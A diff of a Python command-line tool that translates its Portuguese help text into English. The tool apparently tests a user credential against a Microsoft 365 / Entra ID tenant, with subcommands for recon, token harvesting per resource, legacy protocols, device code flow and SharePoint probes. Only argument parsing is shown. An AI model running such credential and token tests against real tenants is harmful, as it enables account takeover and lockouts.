+    common.add_argument("--report", help="save a JSON report (no password/token)")
     common.add_argument("--skip-preflight", action="store_true",
-                        help="pula a validacao inicial de senha (risco de lockout)")
+                        help="skip the initial password validation (lockout risk)")
     common.add_argument("--no-azmap", action="store_true",
-                        help="nao consultar azmap.dev (OPSEC: evita enviar o dominio a terceiros)")
+                        help="do not query azmap.dev (OPSEC: avoids sending the domain to a third party)")
 
-    p_recon = sub.add_parser("recon", parents=[common], help="recon publico do tenant")
-    p_recon.add_argument("--related", action="store_true", help="lista todos os dominios relacionados")
+    p_recon = sub.add_parser("recon", parents=[common], help="public recon of the tenant")
+    p_recon.add_argument("--related", action="store_true", help="list all related domains")
     p_recon.set_defaults(func=cmd_recon)
 
-    p_matrix = sub.add_parser("matrix", parents=[common], help="matriz de token por recurso")
-    p_matrix.add_argument("--probe", action="store_true", help="faz GETs read-only com os tokens")
-    p_matrix.add_argument("--extended", action="store_true", help="inclui Teams/ASM/Outlook REST")
-    p_matrix.add_argument("--only", help="lista de chaves: graph,arm,aadgraph,sharepoint,...")
-    p_matrix.add_argument("--save-tokens", help="grava tokens em JSON 0600 (apague depois)")
-    p_matrix.add_argument("--dry-run", action="store_true", help="apenas lista os recursos")
+    p_matrix = sub.add_parser("matrix", parents=[common], help="token matrix per resource")
+    p_matrix.add_argument("--probe", action="store_true", help="do read-only GETs with the tokens")
+    p_matrix.add_argument("--extended", action="store_true", help="include Teams/ASM/Outlook REST")
+    p_matrix.add_argument("--only", help="list of keys: graph,arm,aadgraph,sharepoint,...")
+    p_matrix.add_argument("--save-tokens", help="write tokens to JSON 0600 (delete afterwards)")
+    p_matrix.add_argument("--dry-run", action="store_true", help="only list the resources")
     p_matrix.set_defaults(func=cmd_matrix)
 
-    p_legacy = sub.add_parser("legacy", parents=[common], help="protocolos legados")
+    p_legacy = sub.add_parser("legacy", parents=[common], help="legacy protocols")
     p_legacy.set_defaults(func=cmd_legacy)
 
     p_dc = sub.add_parser("devicecode", parents=[common], help="device code flow")
-    p_dc.add_argument("--resource", help="chave do recurso (graph, arm, ...) ou scope completo")
+    p_dc.add_argument("--resource", help="resource key (graph, arm, ...) or full scope")
     p_dc.set_defaults(func=cmd_devicecode)
 
-    p_spo = sub.add_parser("spo", parents=[common], help="descoberta de host + testes no SharePoint")
-    p_spo.add_argument("--onedrive", action="store_true", help="testa tambem o OneDrive (<prefixo>-my)")
+    p_spo = sub.add_parser("spo", parents=[common], help="host discovery + SharePoint tests")
+    p_spo.add_argument("--onedrive", action="store_true", help="also test OneDrive (<prefix>-my)")
     p_spo.set_defaults(func=cmd_spo)
 
     p_all = sub.add_parser("check-all", parents=[common],
-                           help="executa todas as fases (client-ids, recursos, v1, legado)")
-    p_all.add_argument("--probe", action="store_true", help="probes read-only com os tokens obtidos")
-    p_all.add_argument("--save-tokens", help="grava tokens em JSON 0600 (apague depois)")
+                           help="run all phases (client-ids, resources, v1, legacy)")
+    p_all.add_argument("--probe", action="store_true", help="read-only probes with the obtained tokens")
+    p_all.add_argument("--save-tokens", help="write tokens to JSON 0600 (delete afterwards)")
     p_all.add_argument("--max-requests", type=int, default=220,
-                       help="teto de requisicoes de token (padrao 220)")
-    p_all.add_argument("--client-ids", help="client-ids adicionais, separados por virgula")
-    p_all.add_argument("--skip-legacy", action="store_true", help="nao testar protocolos legados")
-    p_all.add_argument("--devicecode", action="store_true", help="inclui um fluxo device code")
-    p_all.add_argument("--dry-run", action="store_true", help="mostra o plano sem enviar requisicoes")
+                       help="token request cap (default 220)")
+    p_all.add_argument("--client-ids", help="additional client-ids, comma-separated")
+    p_all.add_argument("--skip-legacy", action="store_true", help="do not test legacy protocols")
+    p_all.add_argument("--devicecode", action="store_true", help="include a device code flow")
+    p_all.add_argument("--dry-run", action="store_true", help="show the plan without sending requests")
     p_all.add_argument("--legacy-authoritative", action="store_true",
-                       help="confia nos protocolos legados (nao no OAuth) para decidir se a "
-                            "credencial e valida; so quando nenhum token foi emitido")
+                       help="trust the legacy protocols (not OAuth) to decide whether the "
+                            "credential is valid; only when no token was issued")
     p_all.set_defaults(func=cmd_check_all)
 
     args = parser.parse_args(argv)
@@ -1790,7 +1790,7 @@ def main():
         if getattr(args, "user", None) and "@" in args.user:
             args.tenant = args.user.split("@", 1)[1]
         else:
-            parser.error("informe --tenant <dominio|tenant-id> ou --user <upn>")
+            parser.error("provide --tenant <domain|tenant-id> or --user <upn>")
     return args.func(args)
 
 
